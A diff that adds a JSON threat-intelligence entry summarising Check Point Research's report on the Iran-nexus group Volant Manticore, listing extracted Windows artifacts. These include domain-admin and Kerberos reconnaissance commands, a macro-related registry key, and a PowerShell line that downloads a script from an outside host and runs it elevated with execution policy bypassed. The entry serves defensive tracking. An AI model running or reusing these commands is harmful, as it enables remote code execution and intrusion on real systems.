@@ -1,0 +1,40 @@
+{
+ "id": "2026-11-24-checkpoint-volant-manticore-flying-under-the-radar",
+ "source": "checkpoint",
+ "sourceName": "Check Point Research",
+ "title": "Volant Manticore: Flying Under the Radar",
+ "url": "https://research.checkpoint.com/2026/volant-manticore-flying-under-the-radar/",
+ "published": "2026-11-24",
+ "summary": "Key Points Introduction Check Point Research is tracking a previously undocumented Iran-nexus threat group who we named Volant Manticore. What started in July 2026 as a single backdoor delivered to a Cyprus-based airline through a fake CV has since expanded into a broader cluster of activity that we traced back to September 2025. MuddyWater is […]",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain admins\" /domain",
+   "program": "net.exe",
+   "section": "Whacking the Piñata"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nslookup -q=srv _kerberos._tcp",
+   "program": "nslookup.exe",
+   "section": "Whacking the Piñata"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-WebRequest -Uri 'https://remote.medochomie.com/api/ClientDownloads/WindowsInstaller/0f3db892-22d4-4479-a7ec-e54a375bd19c' -OutFile \"${env:TEMP}\\Install-Remotely.ps1\" -UseBasicParsing; Start-Process -FilePath 'powershell.exe' -ArgumentList (\"-executionpolicy\", \"bypass\", \"-f\", \"${env:TEMP}\\Install-Remotely.ps1\") -Verb RunAs;",
+   "section": "Whacking the Piñata"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\SOFTWARE\\Microsoft\\Office\\16.0\\Word\\Security\\AccessVBOM",
+   "section": "January 2026: Military-Themed Lure Likely Targeting a Cypriot Government Entity"
+  }
+ ]
+}
